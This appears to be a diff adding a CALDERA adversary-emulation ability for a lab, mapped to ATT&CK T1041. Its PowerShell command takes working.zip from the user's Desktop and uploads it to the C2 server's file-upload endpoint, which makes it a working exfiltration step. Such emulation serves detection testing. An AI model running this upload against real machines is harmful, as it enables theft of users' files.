@@ -1,0 +1,22 @@
+- requirements: []
+  name: Data from staged file and Exfiltration over C2 Channel Lab Part 2
+  description: Uploads the staged working.zip from NASHUA to CALDERA for lab telemetry
+    testing.
+  tactic: exfiltration
+  technique_id: T1041
+  technique_name: Exfiltration Over C2 Channel
+  executors:
+  - cleanup: []
+    timeout: 60
+    platform: windows
+    name: psh
+    payloads:
+    - upload.ps1
+    parsers: []
+    command: '$ErrorActionPreference=''Stop'';$archive=Join-Path $env:USERPROFILE
+      ''Desktop\working.zip'';if (-not (Test-Path -LiteralPath $archive -PathType
+      Leaf)) { throw "Archive missing: $archive" };Import-Module .\upload.ps1 -Verbose
+      -Force -ErrorAction Stop;$uri=''#{server}/file/upload''.Replace(''\:'','':'');Invoke-MultipartFormDataUpload
+      -InFile $archive -Uri $uri -AgentPaw ''#{paw}'' -ErrorAction Stop;Write-Output
+      ''Upload completed'';'
+  id: 49af4d9b-f104-470d-887b-a53385527fc9
